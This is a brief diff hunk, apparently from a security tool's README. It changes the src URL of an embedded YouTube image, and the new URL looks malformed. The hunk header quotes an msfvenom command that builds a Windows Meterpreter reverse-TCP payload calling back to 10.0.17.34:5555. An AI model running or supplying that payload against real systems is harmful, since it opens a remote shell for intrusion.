@@ -388,7 +388,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 
 <p align="center">
   <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c">
-    <img src="https://www.youtube.com/watch?v=6vIU7ojCW2c" alt="Watch the video" width="600">
+    <img src="https://www.youtube.com/v=6vIU7ojCW2c" alt="Watch the video" width="600">
   </a>
 </p>
 
